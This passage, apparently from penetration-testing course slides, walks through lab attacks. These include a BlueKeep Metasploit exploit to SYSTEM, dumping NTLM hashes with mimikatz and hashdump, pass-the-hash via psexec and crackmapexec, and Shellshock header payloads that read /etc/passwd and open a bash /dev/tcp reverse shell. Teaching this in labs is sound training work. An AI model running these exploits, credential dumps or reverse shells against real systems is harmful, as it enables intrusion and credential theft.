+[+] 10.10.10.7:3389 - The target is vulnerable. The target attempted cleanup of the incorrectly-bound MS_T120 channel.
+[*] 10.10.10.7:3389 - Scanned 1 of 1 hosts (100% complete)
+[*] 10.10.10.7:3389 - The target is vulnerable. The target attempted cleanup of the incorrectly-bound MS_T120 channel.
+
+
+PAGE 32
+======
+
+[1] BLUEKEEP EXPLOIT — SESSION OPENED AND SYSTEM PRIVILEGES
+
+msf6 exploit(windows/rdp/cve_2019_0708_bluekeep_rce) > set target 2
+target => 2
+msf6 exploit(windows/rdp/cve_2019_0708_bluekeep_rce) > exploit
+
+[*] Started reverse TCP handler on 10.10.10.10:4444
+[*] 10.10.10.7:3389 - Running automatic check ("set AutoCheck false" to disable)
+[*] 10.10.10.7:3389 - Using auxiliary/scanner/rdp/cve_2019_0708_bluekeep as check
+[+] 10.10.10.7:3389 - The target is vulnerable. The target attempted cleanup of the incorrectly-bound MS_T120 channel.
+[*] 10.10.10.7:3389 - Scanned 1 of 1 hosts (100% complete)
+[*] 10.10.10.7:3389 - The target is vulnerable. The target attempted cleanup of the incorrectly-bound MS_T120 channel.
+[*] 10.10.10.7:3389 - Using CHUNK grooming strategy. Size 250MB, target address 0xfffffa8011e07000, Channel count 1.
+[!] 10.10.10.7:3389 - <---------------- | Entering Danger Zone | ---------------->
+[*] 10.10.10.7:3389 - Surfing channels ...
+[*] 10.10.10.7:3389 - Lobbing eggs ...
+[*] 10.10.10.7:3389 - Forcing the USE of FREE'd object ...
+[!] 10.10.10.7:3389 - <---------------- | Leaving Danger Zone | ---------------->
+[*] Sending stage (200262 bytes) to 10.10.10.7
+[*] Meterpreter session 1 opened (10.10.10.10:4444 -> 10.10.10.7:49163 ) at 2021-12-26 17:27:05 -0500
+
+meterpreter > sysinfo
+Computer        : WIN7-PC
+OS              : Windows 7 (6.1 Build 7601, Service Pack 1).
+Architecture    : x64
+System Language : en_US
+Domain          : WORKGROUP
+Logged On Users : 2
+Meterpreter     : x64/windows
+meterpreter > getuid
+Server username: NT AUTHORITY\SYSTEM
+meterpreter >
+
+
+[2] PASS-THE-HASH
+
+Pass-The-Hash
+
+  • Pass-the-hash is an exploitation technique that involves capturing or
+    harvesting NTLM hashes or clear-text passwords and utilizing them to
+    authenticate with the target legitimately.
+
+  • We can use multiple tools to facilitate a Pass-The-Hash attack:
+    • Metasploit PSExec module
+    • Crackmapexec
+
+  • This technique will allow us to obtain access to the target system via
+    legitimate credentials as opposed to obtaining access via service
+    exploitation.
+
+
+PAGE 33
+======
+
+[1] SEARCHING FOR THE BADBLUE MODULE
+
+=[ metasploit v6.0.18-dev                                      ]
++ -- --=[ 2084 exploits - 1124 auxiliary - 352 post           ]
++ -- --=[ 596 payloads - 45 encoders - 10 nops                ]
++ -- --=[ 7 evasion                                           ]
+
+Metasploit tip: View advanced module options with advanced
+
+msf6 > search badblue
+
+Matching Modules
+================
+
+   #  Name                                       Disclosure Date  Rank   Check  Description
+   -  ----                                       ---------------  ----   -----  -----------
+   0  exploit/windows/http/badblue_ext_overflow   2003-04-20       great  Yes    BadBlue 2.5 EXT.dll Buffer Overflow
+   1  exploit/windows/http/badblue_passthru       2007-12-10       great  No     BadBlue 2.72b PassThru Buffer Overflow
+
+Interact with a module by name or index. For example info 1, use 1 or use exploit/windows/http/badblue_passthru
+
+msf6 > use 1
+No payload configured, defaulting to windows/meterpreter/reverse_tcp
+msf6 exploit(windows/http/badblue_passthru) >
+
+
+[2] MIGRATING TO LSASS AND LOADING KIWI (MIMIKATZ)
+
+meterpreter > pgrep lsass
+780
+meterpreter > migrate 780
+[*] Migrating from 4208 to 780...
+[*] Migration completed successfully.
+meterpreter > getuid
+Server username: NT AUTHORITY\SYSTEM
+meterpreter > load kiwi
+Loading extension kiwi...
+  .#####.   mimikatz 2.2.0 20191125 (x64/windows)
+ .## ^ ##.  "A La Vie, A L'Amour" - (oe.eo)
+ ## / \ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )
+ ## \ / ##       > http://blog.gentilkiwi.com/mimikatz
+ '## v ##'       Vincent LE TOUX ( vincent.letoux@gmail.com )
+  '#####'        > http://pingcastle.com / http://mysmartlogon.com   ***/
+
+Success.
+meterpreter > lsa_dump_sam
+[+] Running as SYSTEM
+[*] Dumping SAM
+
+
+PAGE 34
+======
+
+[1] LSA_DUMP_SAM OUTPUT (LOCAL ACCOUNTS AND NTLM HASHES)
+
+[+] Running as SYSTEM
+[*] Dumping SAM
+
+Domain : ATTACKDEFENSE
+SysKey : 377af00de68bdc918d22c57a263d38326
+Local SID : S-1-5-21-3688751335-3073641799-161370460[ line cut off at the right edge ]
+
+SAMKey : 858f5bda5c99e45094a6a1387241a33d
+
+RID  : 000001f4 (500)
+User : Administrator
+Hash NTLM: e3c61a68f1b89ee6c8ba9507378dc88d
+
+RID  : 000001f5 (501)
+User : Guest
+
+RID  : 000001f7 (503)
+User : DefaultAccount
+
+RID  : 000001f8 (504)
+User : WDAGUtilityAccount
+Hash NTLM: 58f8e0214224aebc2c5f82fb7cb47ca1
+
+RID  : 000003f0 (1008)
+User : student
+Hash NTLM: bd4ca1fbe028f3c5066467a7f6a73b0b
+
+meterpreter >
+
+
+[2] HASHDDUMP OF THE LOCAL SAM
+
+meterpreter > hashdump
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:e3c61a68f1b89ee6c8ba9507378dc88d:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+student:1008:aad3b435b51404eeaad3b435b51404ee:bd4ca1fbe028f3c5066467a7f6a73b0b:::
+WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:58f8e0214224aebc2c5f82fb7cb47ca1:::
+meterpreter >
+
+
+PAGE 35
+======
+
+[1] PAYLOAD OPTIONS, ACTIVE SESSIONS AND CHANGING LPORT
+
+Name      Current Setting  Required  Description
+----      ---------------  --------  -----------
+EXITFUNC  thread           yes       Exit technique (Accepted: '', seh, thread, process, none)
+LHOST     10.10.5.2        yes       The listen address (an interface may be specified)
+LPORT     4444             yes       The listen port
+
+Exploit target:
+
+Id  Name
+--  ----
+0   Automatic
+
+msf6 exploit(windows/smb/psexec) > sessions
+
+Active sessions
+===============
+
+Id  Name       Type         Information                                    Connection
+--  ----       ----         -----------                                    ----------
+1   meterpreter x64/windows NT AUTHORITY\SYSTEM @ ATTACKDEFENSE             10.10.5.2:4444 -> 10.2.28.132:49899 (10.2.28.132)
+
+msf6 exploit(windows/smb/psexec) > set LPORT 4422
+LPORT => 4422
+msf6 exploit(windows/smb/psexec) >
+
+
+[2] PSExec MODULE — SHOW OPTIONS
+
+msf6 exploit(windows/smb/psexec) >
+
+msf6 exploit(windows/smb/psexec) > show options
+
+Module options (exploit/windows/smb/psexec):
+
+Name                  Current Setting  Required  Description
+----                  ---------------  --------  -----------
+RHOSTS                                 yes       The target host(s), range CIDR identifier, or hosts file with syntax 'file:<path>'
+RPORT                 445              yes       The SMB service port (TCP)
+SERVICE_DESCRIPTION                    no        Service description to to be used on target for pretty listing
+SERVICE_DISPLAY_NAME                   no        The service display name
+SERVICE_NAME                           no        The service name
+SHARE                 (ADMIN$)         no        The share to connect to, can be an admin share (ADMIN$,C$,...) or a normal read/write folder share
+SMBDomain                              no        The Windows domain to use for authentication
+SMBPass                                no        The password for the specified username
+SMBUser                                no        The username to authenticate as
+
+Payload options (windows/meterpreter/reverse_tcp):
+
+Name      Current Setting  Required  Description
+----      ---------------  --------  -----------
+EXITFUNC  thread           yes       Exit technique (Accepted: '', seh, thread, process, none)
+LHOST     10.10.5.2        yes       The listen address (an interface may be specified)
+LPORT     4444             yes       The listen port
+
+
+PAGE 36
+======
+
+[1] PSExec PASS-THE-HASH — FIRST ATTEMPT (PowerShell TARGET)
+
+Id  Name       Type         Information                           Connection
+--  ----       ----         -----------                           ----------
+1   meterpreter x64/windows NT AUTHORITY\SYSTEM @ ATTACKDEFENSE   10.10.5.2:4444 -> 10.2.28.132:49899 (10.2.28.132)
+
+msf6 exploit(windows/smb/psexec) > set LPORT 4422
+LPORT => 4422
+msf6 exploit(windows/smb/psexec) > set RHOSTS 10.2.28.132
+RHOSTS => 10.2.28.132
+msf6 exploit(windows/smb/psexec) > set SMBUser Administrator
+SMBUser => Administrator
+msf6 exploit(windows/smb/psexec) > set SMBPass aad3b435b51404eeaad3b435b51404ee:e3c61a68f1b89ee6c8ba9507378dc88d
+SMBPass => aad3b435b51404eeaad3b435b51404ee:e3c61a68f1b89ee6c8ba9507378dc88d
+msf6 exploit(windows/smb/psexec) > exploit
+
+[*] Started reverse TCP handler on 10.10.5.2:4422
+[*] 10.2.28.132:445 - Connecting to the server...
+[*] 10.2.28.132:445 - Authenticating to 10.2.28.132:445 as user 'Administrator'...
+[*] 10.2.28.132:445 - Selecting PowerShell target
+[*] 10.2.28.132:445 - Executing the payload...
+[+] 10.2.28.132:445 - Service start timed out, OK if running a command or non-service executable...
+[*] Exploit completed, but no session was created.
+
+
+[2] PSExec PASS-THE-HASH WITH THE "Native upload" TARGET
+
+msf6 exploit(windows/smb/psexec) > set target
+set target 0                set target 4                set target Native\ upload
+set target 1                set target Automatic        set target PowerShell
+set target 2                set target Command
+set target 3                set target MOF\ upload
+
+msf6 exploit(windows/smb/psexec) > set target Native\ upload
+target => Native upload
+msf6 exploit(windows/smb/psexec) > exploit
+
+[*] Started reverse TCP handler on 10.10.5.2:4422
+[*] 10.2.28.132:445 - Connecting to the server...
+[*] 10.2.28.132:445 - Authenticating to 10.2.28.132:445 as user 'Administrator'...
+[!] 10.2.28.132:445 - peer_native_os is only available with SMB1 (current version: SMB3)
+[*] 10.2.28.132:445 - Uploading payload... wbULPeQK.exe
+[*] 10.2.28.132:445 - Created \wbULPeQK.exe...
+[*] Sending stage (175174 bytes) to 10.2.28.132
+[+] 10.2.28.132:445 - Service started successfully...
+[*] 10.2.28.132:445 - Deleting \wbULPeQK.exe...
+[*] Meterpreter session 2 opened (10.10.5.2:4422 -> 10.2.28.132:50091) at 2021-12-31 04:32:35 +0530
+
+
+PAGE 37
+======
+
+[1] CRACKMAPEXEC — PASS-THE-HASH AUTHENTICATION
+
+root@attackdefense:~# crackmapexec smb 10.2.28.132
+
+root@attackdefense:~# crackmapexec smb 10.2.28.132 -u Administrator -p "e3c61a68f1b89ee6c8ba9507378dc88d"
+First time use detected
+Creating home directory structure
+Creating default workspace
+Initializing MSSQL protocol database
+Initializing SMB protocol database
+Initializing LDAP protocol database
+Initializing WINRM protocol database
+Initializing SSH protocol database
+Copying default configuration file
+Generating SSL certificate
+10.2.28.132 445 ATTACKDEFENSE Windows 10.0 Build 17763 x64 (name:ATTACKDEFENSE) (domain:AttackDefense) (signing:False) (SMBv1:False)
+10.2.28.132 445 ATTACKDEFENSE AttackDefense\Administrator:e3c61a68f1b89ee6c8ba9507378dc88d STATUS_LOGON_FAILURE
+
+root@attackdefense:~# crackmapexec smb 10.2.28.132 -u Administrator -H "e3c61a68f1b89ee6c8ba9507378dc88d"
+10.2.28.132 445 ATTACKDEFENSE Windows 10.0 Build 17763 x64 (name:ATTACKDEFENSE) (domain:AttackDefense) (signing:False) (SMBv1:False)
+10.2.28.132 445 ATTACKDEFENSE [+] AttackDefense\Administrator e3c61a68f1b89ee6c8ba9507378dc88d
+root@attackdefense:~# crackmapexec smb 10.2.28.132 -u Administrator -H "e3c61a68f1b89ee6c8ba9507378dc88d" -x "ipconfig"
+
+
+[2] FREQUENTLY EXPLOITED LINUX SERVICES
+
+Frequently Exploited Linux Services
+
+Linux is a free and open source operating system that is comprised of the Linux
+kernel, which was developed by Linus Torvalds, and the GNU toolkit, which is a
+collection of software and utilities that was started and developed by Richard
+Stallman.
+
+This combination of open source software is what makes up the Linux OS as a
+whole, and it is commonly referred to as GNU/Linux.
+
+Linux has various use cases, however, it is typically deployed as a server
+operating system. For this reason, there are specific services and protocols
+that will typically be found running on a Linux server.
+
+These services provide an attacker with an access vector that they can utilize
+to gain access to a target host.
+
+Having a good understanding of what these services are, how they work and their
+potential vulnerabilities is a vitally important skill to have as a penetration
+tester.
+
+
+PAGE 38
+======
+
+[1] FREQUENTLY EXPLOITED LINUX SERVICES — TABLE
+
+Protocol/Service       Ports           Purpose
+-------------------------------------------------------------------------------
+Apache Web Server      TCP ports       Free and open source cross-platform web
+                       80/443          server released under the Apache License
+                                       2.0. Apache accounts for over 80% of web
+                                       servers globally.
+
+SSH (Secure Shell)     TCP ports 22    SSH is a cryptographic remote access
+                                       protocol that is used to remotely access
+                                       and control systems over an unsecured
+                                       network. SSH was developed as a secure
+                                       successor to telnet.
+
+FTP (File Transfer     TCP port 21     FTP (File Transfer Protocol) is a protocol
+Protocol)                              that uses TCP port 21 and is used to
+                                       facilitate file sharing between a server
+                                       and client/clients and vice versa.
+
+SAMBA                  TCP port 445    Samba is the Linux implementation of SMB,
+                                       and allows Windows systems to access Linux
+                                       shares and devices.
+
+
+[2] CVE-2014-6271 - SHELLSHOCK
+
+CVE-2014-6271 - Shellshock
+
+  • Shellshock (CVE-2014-6271) is the name given to a family of vulnerabilities
+    in the Bash shell (since V1.3) that allow an attacker to execute remote
+    arbitrary commands via Bash, consequently allowing the attacker to obtain
+    remote access to the target system via a reverse shell.
+
+  • The Shellshock vulnerability was discovered by Stéphane Chazelas on the 12th
+    of September 2014 and was made public on the 24th of September 2014.
+
+  • Bash is a *Nix shell that is part of the GNU project and is the default shell
+    for most Linux distributions.
+
+
+PAGE 39
+======
+
+[1] CVE-2014-6271 - SHELLSHOCK (CAUSE)
+
+CVE-2014-6271 - Shellshock
+
+The Shellshock vulnerability is caused by a vulnerability in Bash, whereby Bash
+mistakenly executes trailing commands after a series of characters: () { :; };
+
+This vulnerability only affects Linux as Windows does not use utilize Bash as it
+is not a *Nix based operating system.
+
+In the context of remote exploitation, Apache web servers configured to run CGI
+scripts or .sh scripts are also vulnerable to this attack.
+
+CGI (Common Gateway Interface) scripts are used by Apache to execute arbitrary
+commands on the Linux system, after which the output is displayed to the client.
+
+
+[2] SHELLSHOCK EXPLOITATION
+
+Shellshock Exploitation
+
+In order to exploit this vulnerability, you will need to locate an input vector
+or script that allows you to communicate with Bash.
+
+In the context of an Apache web server, we can utilize any legitimate CGI scripts
+accessible on the web server.
+
+Whenever a CGI script is executed, the web server will initiate a new process and
+run the CGI script with Bash.
+
+This vulnerability can be exploited both manually and automatically with the use
+of an MSF exploit module.
+
+
+PAGE 40
+======
+
+[1] NMAP SERVICE SCAN OF THE TARGET WEB SERVER
+
+root@attackdefense:~# nmap -sV 192.24.241.3
+Starting Nmap 7.70 ( https://nmap.org ) at 2022-01-02 04:07 IST
+Nmap scan report for target-1 (192.24.241.3)
+Host is up (0.000011s latency).
+Not shown: 999 closed ports
+PORT   STATE SERVICE VERSION
+80/tcp open  http    Apache httpd 2.4.6 ((Unix))
+MAC Address: 02:42:C0:18:F1:03 (Unknown)
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 6.57 seconds
+root@attackdefense:~#
+
+
+[2] THE WEB APPLICATION IN THE BROWSER
+
+192.24.241.3
+
+UNDER CONSTRUCTION
+
+The Website will be online in 0d 23h 57m 24s
+
+
+PAGE 41
+======
+
+[1] SOURCE OF THE CGI PAGE (gettime.cgi)
+
+<!DOCTYPE html>
+<html>
+<head>
+<style>
+body {
+background-image: url('static/images/background.jpg');
+background-repeat: no-repeat;
+background-attachment: fixed;
+background-position: center;
+}
+</style>
+<script>
+setInterval(function() {
+var xhttp = new XMLHttpRequest();
+xhttp.onreadystatechange = function() {
+if (this.readyState == 4 & this.status == 200) {
+document.getElementById("output").innerHTML = this.responseText;
+}
+};
+xhttp.open("GET", "/gettime.cgi", true);
+xhttp.send();
+}, 1000);
+</script>
+</head>
+<body>
+<div style="position: fixed; top:67%; left:40%" id="output" ></div>
+</body>
+</html>
+
+
+PAGE 42
+======
+
+[1] NMAP http-shellshock SCRIPT AGAINST gettime.cgi
+
+root@attackdefense:~# nmap -sV 192.24.241.3 --script=http-shellshock --script-args "http-shellshock.uri=/gettime.cgi"
+Starting Nmap 7.70 ( https://nmap.org ) at 2022-01-02 04:10 IST
+Nmap scan report for target-1 (192.24.241.3)
+Host is up (0.000011s latency).
+Not shown: 999 closed ports
+PORT   STATE SERVICE VERSION
+80/tcp open  http    Apache httpd 2.4.6 ((Unix))
+|_http-server-header: Apache/2.4.6 (Unix)
+| http-shellshock:
+|   VULNERABLE:
+|   HTTP Shellshock vulnerability
+|     State: VULNERABLE (Exploitable)
+|     IDs:  CVE:CVE-2014-6271
+|     This web application might be affected by the vulnerability known as Shellshock. It seems the server
+|     is executing commands injected via malicious HTTP headers.
+|
+|     Disclosure date: 2014-09-24
+|     References:
+|       http://www.openwall.com/lists/oss-security/2014/09/24/10
+|       http://seclists.org/oss-sec/2014/q3/685
+|       https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2014-7169
+|       https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2014-6271
+
+MAC Address: 02:42:C0:18:F1:03 (Unknown)
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 6.60 seconds
+root@attackdefense:~#
+
+
+[2] BURP SUITE — SHELLSHOCK IN THE User-Agent HEADER (cat /etc/passwd)
+
+Target: http://192.24.241.3
+
+Request (Raw)
+  GET /gettime.cgi HTTP/1.1
+  Host: 192.24.241.3
+  User-Agent: () { :; }; echo; echo; /bin/bash -c 'cat /etc/passwd'
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+  Accept-Language: en-US,en;q=0.5
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  Upgrade-Insecure-Requests: 1
+  Cache-Control: max-age=0
+
+Response (Raw)
+  HTTP/1.1 200 OK
+  Date: Sat, 01 Jan 2022 22:43:46 GMT
+  Server: Apache/2.4.6 (Unix)
+  Connection: close
+  Content-Length: 957
+
+  root:x:0:0:root:/root:/bin/bash
+  daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+  bin:x:2:2:bin:/bin:/usr/sbin/nologin
+  sys:x:3:3:sys:/dev:/usr/sbin/nologin
+  sync:x:4:65534:sync:/bin:/bin/sync
+  games:x:5:60:games:/usr/games:/usr/sbin/nologin
+  man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+  lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+  mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+  news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+  uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+  proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+  www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+  backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+  list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+  irc:x:39:39:ircd:/var/run/ircd:/usr/sbin/nologin
+  gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+  nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+  libuuid:x:100:101::/var/lib/libuuid:
+  syslog:x:101:104::/home/syslog:/bin/false
+
+  Done: 1,082 bytes | 202 millis
+
+
+PAGE 43
+======
+
+[1] NETCAT LISTENER FOR THE REVERSE SHELL
+
+root@attackdefense:~# nc -nvlp 1234
+Ncat: Version 7.80 ( https://nmap.org/ncat )
+Ncat: Listening on :::1234
+Ncat: Listening on 0.0.0.0:1234
+
+
+[2] BURP SUITE — SHELLSHOCK REVERSE SHELL PAYLOAD
+
+Request (Raw)
+  1  GET /gettime.cgi HTTP/1.1
+  2  Host: 192.24.241.3
+  3  User-Agent: () { :; }; echo; echo; /bin/bash -c 'bash -i>&/dev/tcp/192.24.241.2/1234 0>&1'
+  4  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+  5  Accept-Language: en-US,en;q=0.5
+  6  Accept-Encoding: gzip, deflate
+  7  Connection: close
+  8  Upgrade-Insecure-Requests: 1
+  9  Cache-Control: max-age=0
+
+
+PAGE 44
+======
+
+[1] MSFCONSOLE SEARCH FOR SHELLSHOCK MODULES
+
+   #   Name                                                   Disclosure Date  Rank       Check  Description
+   -   ----                                                   ---------------  ----       -----  -----------
+   0   auxiliary/scanner/http/apache_mod_cgi_bash_env          2014-09-24       normal     Yes    Apache mod_cgi Bash Environment Variable Injection (Shellshock) Scanner
+   1   auxiliary/server/dhclient_bash_env                      2014-09-24       normal     No     DHCP Client Bash Environment Variable Code Injection (Shellshock)
+   2   exploit/linux/http/advantech_switch_bash_env_exec        2015-12-01       excellent  Yes    Advantech Switch Bash Environment Variable Code Injection (Shellshock)
+   3   exploit/linux/http/ipfire_bashbug_exec                   2014-09-29       excellent  Yes    IPFire Bash Environment Variable Injection (Shellshock)
+   4   exploit/multi/ftp/pureftpd_bash_env_exec                 2014-09-24       excellent  Yes    Pure-FTPd External Authentication Bash Environment Variable Code Injection (Shellshock)
+   5   exploit/multi/http/apache_mod_cgi_bash_env_exec          2014-09-24       excellent  Yes    Apache mod_cgi Bash Environment Variable Code Injection (Shellshock)
+   6   exploit/multi/http/cups_bash_env_exec                    2014-09-24       excellent  Yes    CUPS Filter Bash Environment Variable Code Injection (Shellshock)
+   7   exploit/multi/misc/legend_bot_exec                       2015-04-27       excellent  Yes    Legend Perl IRC Bot Remote Code Execution
+   8   exploit/multi/misc/xdh_x_exec                            2015-12-04       excellent  Yes    Xdh / LinuxNet Perlbot / f Bot IRC Bot Remote Code Execution
+   9   exploit/osx/local/vmware_bash_function_root              2014-09-24       normal     Yes    OS X VMWare Fusion Privilege Escalation via Bash Environment Code Injection (Shellshock)
+   10  exploit/unix/dhcp/bash_environment                      2014-09-24       excellent  No     Dhclient Bash Environment Variable Injection (Shellshock)
+   11  exploit/unix/smtp/qmail_bash_env_exec                    2014-09-24       normal     No     Qmail SMTP Bash Environment Variable Injection (Shellshock)
+
+msf5 >
+
+
+[2] APACHE mod_cgi SHELLSHOCK EXPLOIT AGAINST /gettime.cgi
+
+URIPATH  no  The URI to use for this exploit (default is random)
+VHOST    no  HTTP server virtual host
+
+Exploit target:
+
+Id  Name
+--  ----
+0   Linux x86
+
+msf5 exploit(multi/http/apache_mod_cgi_bash_env_exec) > set RHOSTS 192.24.241.3
+RHOSTS => 192.24.241.3
+msf5 exploit(multi/http/apache_mod_cgi_bash_env_exec) > set TARGETURI /gettime.cgi
+TARGETURI => /gettime.cgi
+msf5 exploit(multi/http/apache_mod_cgi_bash_env_exec) > exploit
+
+[*] Started reverse TCP handler on 192.24.241.2:4444
+[*] Command Stager progress - 100.46% done (1097/1092 bytes)
+[*] Sending stage (985320 bytes) to 192.24.241.3
+[*] Meterpreter session 1 opened (192.24.241.2:4444 -> 192.24.241.3:59544) at 2022-01-02 04:20:27 +0530
+
+meterpreter > sysinfo
+Computer     : 192.24.241.3
+OS           : Ubuntu 14.04 (Linux 5.4.0-91-generic)
+Architecture : x64
+BuildTuple   : i486-linux-musl
+Meterpreter   : x86/linux
+meterpreter >
+
+
+PAGE 45
+======
+
+[1] SHELLSHOCK EXPLOIT — SESSION AND SYSTEM INFO (CLOSER VIEW)
+
+msf5 exploit(multi/http/apache_mod_cgi_bash_env_exec) > set RHOSTS 192.24.241.3
+RHOSTS => 192.24.241.3
+msf5 exploit(multi/http/apache_mod_cgi_bash_env_exec) > set TARGETURI /gettime.cgi
+TARGETURI => /gettime.cgi
+msf5 exploit(multi/http/apache_mod_cgi_bash_env_exec) > exploit
+
+[*] Started reverse TCP handler on 192.24.241.2:4444
+[*] Command Stager progress - 100.46% done (1097/1092 bytes)
+[*] Sending stage (985320 bytes) to 192.24.241.3
+[*] Meterpreter session 1 opened (192.24.241.2:4444 -> 192.24.241.3:59544) at 2022-01-02 04:20:27 +0530
+
+meterpreter > sysinfo
+Computer     : 192.24.241.3
+OS           : Ubuntu 14.04 (Linux 5.4.0-91-generic)
+Architecture : x64
+BuildTuple   : i486-linux-musl
+Meterpreter   : x86/linux
+
+
+[2] VULNERABILITY SCANNING WITH NESSUS
+
+Vulnerability Scanning With Nessus
+
+Nessus is a proprietary vulnerability scanner developed by Tenable.
+
+We can utilize Nessus to perform a vulnerability scan on a target system, after
+which, we can import the Nessus results in to MSF for analysis and exploitation.
+
+Nessus automates the process of identifying vulnerabilities and also provides us
+with information pertinent to a vulnerability like the CVE code.
+
+We can use the free version of Nessus (Nessus Essentials), which allows us to
+scan upto 16 IPs.
+
+
+PAGE 46
+======
+
+[1] INSTALLING AND STARTING NESSUS
+
+kali@kali:~/Downloads$ ls
+kali@kali:~/Downloads$ chmod +x Nessus-10.0.0-debian6_amd64.deb
+kali@kali:~/Downloads$ sudo dpkg -i Nessus-10.0.0-debian6_amd64.deb
+[sudo] password for kali:
+Selecting previously unselected package nessus.
+(Reading database ... 279002 files and directories currently installed.)
+Preparing to unpack Nessus-10.0.0-debian6_amd64.deb ...
+Unpacking nessus (10.0.0) ...
+Setting up nessus (10.0.0) ...
+Unpacking Nessus Scanner Core Components...
+ - You can start Nessus Scanner by typing /bin/systemctl start nessusd.service
+ - Then go to https://kali:8834/ to configure your scanner
+
+kali@kali:~/Downloads$ sudo systemctl start nessusd.service
+kali@kali:~/Downloads$ sudo systemctl status nessusd.service
+● nessusd.service - The Nessus Vulnerability Scanner
+     Loaded: loaded (/lib/systemd/system/nessusd.service; disabled; vendor preset: disabled)
+     Active: active (running) since Sun 2021-11-14 19:06:42 EST; 27s ago
+   Main PID: 11150 (nessus-service)
+      Tasks: 12 (limit: 4656)
+     Memory: 157.2M
+        CPU: 
+     CGroup: /system.slice/nessusd.service
+             ├─11150 /opt/nessus/sbin/nessus-service -q
+             └─11151 nessusd -q
+
+Nov 14 19:06:42 kali systemd[1]: Started The Nessus Vulnerability Scanner.
+Nov 14 19:06:43 kali nessus-service[11151]: Cached 0 plugin libs in 0msec
+Nov 14 19:06:43 kali nessus-service[11151]: Cached 0 plugin libs in 0msec
+kali@kali:~/Downloads$
+
+
+[2] IMPORTING THE NESSUS SCAN INTO MSF (db_import)
+
+msf6 > db_import /home/kali/Downloads/
+   MS3_fkthix.nessus            Nessus-10.0.0-debian6_amd64.deb
+msf6 > db_import /home/kali/Downloads/MS3_fkthix.nessus
+[*] Importing 'Nessus XML (v2)' data
+[*] Importing host 10.10.10.4
+
+  Importable formats listed by the console autocomplete:
+    Foundstone
+    FusionVM XML
+    Group Policy Preferences Credentials
+    IP Address List
+    IP360 ASPL
+    IP360 XML v3
+    Libpcap Packet Capture
+    Masscan XML
+    Metasploit PWDump Export
+    Metasploit XML
+    Metasploit Zip Export
+    Microsoft Baseline Security Analyzer
+    NeXpose Simple XML
+    NeXpose XML Report
+    Nessus NBE Report
+    Nessus XML (v1)
+    Nessus XML (v2)
+    NetSparker XML
+    Nikto XML
+    Nmap XML
+    OpenVAS Report
+    OpenVAS XML
+    Outpost24 XML
+    Qualys Asset XML
+    Qualys Scan XML
+    Retina XML
+    Spiceworks CSV Export
+    Wapiti XML
+
+
+PAGE 47
+======
+
+[1] VULNS -P 445 (IMPORTED NESSUS RESULTS)
+
+msf6 > vulns -p 445
+
+Vulnerabilities
+===============
+
+Timestamp                Host        Name                                                              References
+---------                ----        ----                                                              ----------
+2021-11-15 00:52:13 UTC  10.10.10.4  MS17-010: Security Update for Microsoft Windows SMB Server (4013389) (ETERNALBLUE) (ETERNALCHAMPION) (ETERNALROMANCE) (ETERNALSYNERGY) (WannaCry) (EternalRocks) (Petya) (uncredentialed check)
+                                     CVE-2017-0143,CVE-2017-0144,CVE-2017-0145,CVE-2017-0146,CVE-2017-0147,CVE-2017-0148,BID-96703,BID-96704,BID-96705,BID-96706,BID-96707,BID-96709,EDB-ID-41891,EDB-ID-41987,MSFT-MS17-010,IAVA-2017-A-0065,MSKB-4012212,MSKB-4012213,MSKB-4012214,MSKB-4012215,MSKB-4012216,MSKB-4012217,MSKB-4012606,MSKB-4013198,MSKB-4013429,MSKB-4012598,MSF-MS17-010 EternalBlue SMB Remote Windows Kernel Pool Corruption,NSS-97833
+2021-11-15 00:52:13 UTC  10.10.10.4  SMB Signing not required                                             NSS-57608
+2021-11-15 00:52:13 UTC  10.10.10.4  Microsoft Windows SMB2 and SMB3 Dialects Supported (remote check)    NSS-106716
+2021-11-15 00:52:13 UTC  10.10.10.4  Microsoft Windows SMB Versions Supported (remote check)              NSS-100871
+2021-11-15 00:52:13 UTC  10.10.10.4  Server Message Block (SMB) Protocol Version 1 Enabled (uncredentialed check)  IAVT-0001-T-0710,NSS-96982
+2021-11-15 00:52:13 UTC  10.10.10.4  WMI Not Available                                                   NSS-135860
+2021-11-15 00:52:13 UTC  10.10.10.4  Microsoft Windows SMB Registry : Nessus Cannot Access the Windows Registry  IAVB-0001-B-0506,NSS-26917
+2021-11-15 00:52:13 UTC  10.10.10.4  Microsoft Windows SMB NativeLanManager Remote System Information Disclosure  NSS-10785
+2021-11-15 00:52:13 UTC  10.10.10.4  DCE Services Enumeration                                            NSS-10736
+2021-11-15 00:52:14 UTC  10.10.10.4  Microsoft Windows SMB Service Detection                           NSS-11011
+
+
+[2] MORE VULNS AND SEARCHING MODULES BY CVE
+
+2021-11-15 00:52:14 UTC  10.10.10.4  Nessus Windows Scan Not Performed with Admin Privileges  IAVB-0001-B-0505,NSS-24786
